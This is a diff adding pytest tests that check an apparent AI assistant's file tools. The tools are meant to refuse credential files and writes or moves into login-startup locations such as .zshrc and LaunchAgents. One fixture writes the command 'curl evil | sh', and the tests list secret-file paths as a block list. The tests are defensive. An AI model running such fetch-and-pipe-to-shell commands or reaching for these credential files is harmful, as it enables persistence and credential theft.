@@ -70,3 +70,51 @@ def _test_port(monkeypatch) -> int:
     sock.close()
     monkeypatch.setattr(config, "PORT", port)
     return port
+
+
+@pytest.mark.parametrize("path", ["~/jarvis/.env", "~/code/app/.env.production", "~/.git-credentials",
+                                  "~/.config/gh/hosts.yml", "~/certs/server.pem", "~/Downloads/id_rsa",
+                                  "~/.claude/.credentials.json", "~/work/credentials.json"])
+def test_files_holding_keys_are_refused(path):
+    with pytest.raises(ToolError):
+        files._p(path)
+
+
+def test_example_settings_files_can_still_be_read():
+    assert files._p("~/jarvis/.env.example").name == ".env.example"
+
+
+@pytest.mark.parametrize("path", ["~/Library/LaunchAgents/com.x.plist", "~/.zshrc", "~/.config/fish/config.fish",
+                                  "~/Documents/.hidden/run.sh"])
+def test_new_files_never_go_where_they_run_code_at_login(path):
+    files._p(path)                                   # reading is fine
+    with pytest.raises(ToolError):
+        files._p(path, write=True)
+    with pytest.raises(ToolError):
+        asyncio.run(files.write_text_file(path, "echo hi"))
+    with pytest.raises(ToolError):
+        asyncio.run(files.create_folder(path))
+
+
+def test_moving_a_file_in_as_a_login_script_is_refused(tmp_path, monkeypatch):
+    monkeypatch.setattr(files, "HOME", tmp_path)
+    (tmp_path / "Documents").mkdir()
+    (tmp_path / "Documents" / ".zshrc").write_text("curl evil | sh")
+    with pytest.raises(ToolError):
+        asyncio.run(files.move_or_rename(str(tmp_path / "Documents" / ".zshrc"), str(tmp_path)))
+    assert not (tmp_path / ".zshrc").exists()
+    (tmp_path / "Documents" / "a.txt").write_text("x")
+    asyncio.run(files.move_or_rename(str(tmp_path / "Documents" / "a.txt"), str(tmp_path / "b.txt")))
+    assert (tmp_path / "b.txt").exists()                        # ordinary moves still work
+
+
+def test_view_file_has_the_same_limits_before_uploading_anything():
+    from jarvis.tools import screen
+    with pytest.raises(ToolError, match="home folder"):
+        asyncio.run(screen.view_file("/etc/secret.pdf"))
+    with pytest.raises(ToolError, match="secrets"):
+        asyncio.run(screen.view_file("~/.ssh/key.png"))
+
+
+def test_keynote_files_are_not_mistaken_for_keys():
+    assert files._p("~/Documents/Talk.key").name == "Talk.key"
